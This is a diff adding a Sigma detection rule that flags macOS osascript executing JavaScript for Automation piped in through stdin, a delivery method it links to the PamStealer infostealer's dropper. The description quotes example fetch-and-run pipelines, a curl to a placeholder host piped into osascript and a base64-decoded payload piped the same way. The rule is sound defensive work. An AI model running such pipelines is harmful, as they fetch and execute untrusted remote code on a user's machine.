@@ -1,0 +1,46 @@
+title: Osascript JXA Execution From Stdin - Possible PamStealer Dropper
+id: 8fb63849-7370-41fb-8b16-17a4949a90ad
+name: macos_osascript_jxa_stdin
+status: experimental
+description: |
+    Detects osascript started with only "-l JavaScript" and no script file or -e argument.
+    In that case osascript reads the JXA source from stdin, for example
+    "curl -s hxxp://x | osascript -l JavaScript" or "echo <b64> | base64 -d | osascript -l JavaScript".
+    PamStealer's first stage is a JXA dropper delivered this way. The dropper fetches its
+    second stage with NSURLSession through the ObjC bridge, so look for a network connection
+    from the same osascript process (see the related rules).
+references:
+    - https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/
+    - https://thehackernews.com/2026/09/pamstealer-macos-malware-adds-live-c2.html
+author: Hunt Desk draft
+date: 2026-11-12
+tags:
+    - attack.execution
+    - attack.t1059.002
+    - attack.t1059.007
+    - detection.emerging-threats
+related:
+    - id: 777ef483-8e7a-41cd-82bd-54a77f402906
+      type: similar
+logsource:
+    category: process_creation
+    product: macos
+detection:
+    selection_img:
+        Image|endswith: '/osascript'
+    selection_cli:
+        # Exactly "osascript -l JavaScript" (path optional, any spacing, any case of the
+        # language name, trailing whitespace allowed). Nothing else may follow, so there is
+        # no script path and no -e.
+        CommandLine|re: '^(\S*/)?osascript\s+-l\s+[Jj][Aa][Vv][Aa][Ss][Cc][Rr][Ii][Pp][Tt]\s*$'
+    condition: all of selection_*
+fields:
+    - Image
+    - CommandLine
+    - ParentImage
+    - ParentCommandLine
+    - User
+falsepositives:
+    - Admin or MDM scripts (Jamf, Kandji, Munki, etc.) that pipe JXA into osascript. Baseline the ParentCommandLine of these and exclude it.
+    - Developer tooling that drives JXA through stdin.
+level: medium
